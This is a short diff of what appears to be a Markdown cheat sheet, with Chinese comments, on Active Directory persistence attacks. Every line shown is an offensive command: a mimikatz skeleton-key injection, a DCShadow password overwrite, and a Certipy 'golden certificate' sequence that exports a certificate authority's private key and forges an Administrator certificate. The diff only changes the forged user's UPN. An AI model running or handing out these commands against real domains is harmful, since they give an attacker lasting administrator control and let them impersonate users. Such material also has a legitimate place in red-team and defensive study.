@@ -35,6 +35,6 @@ mimikatz # misc::skeleton
 mimikatz # lsadump::dcshadow /object:user /attribute:userPassword /value:NewPass
 # 黄金证书（Certipy）
 certipy ca -ca 'CORP-CA' -backup -u administrator -p pass -dc-ip 10.0.0.1   # 导出 CA 私钥
-certipy forge -ca-pfx ca.pfx -upn <EMAIL-REDACTED> -subject 'CN=Administrator,CN=Users,DC=corp,DC=local'
+certipy forge -ca-pfx ca.pfx -upn administrator@corp.local -subject 'CN=Administrator,CN=Users,DC=corp,DC=local'
 ```
 
